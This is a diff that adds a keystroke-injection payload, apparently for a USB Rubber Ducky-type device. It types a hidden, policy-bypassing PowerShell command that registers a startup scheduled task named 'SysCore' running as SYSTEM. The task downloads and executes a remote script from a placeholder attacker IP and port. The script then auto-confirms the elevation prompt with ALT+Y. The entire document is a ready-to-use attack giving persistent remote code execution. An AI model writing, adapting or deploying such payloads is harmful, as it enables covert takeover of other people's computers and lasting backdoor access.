@@ -1,0 +1,12 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$a=New-ScheduledTaskAction -Execute 'powershell'
+STRING  -Argument '-w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';$t=New-ScheduledTaskTrigger
+STRING  -AtStartup;$p=New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel
+STRING  Highest;Register-ScheduledTask -TaskName SysCore -Action $a -Trigger $t -Principal $p -Force"
+ENTER
+DELAY 2500
+ALT y
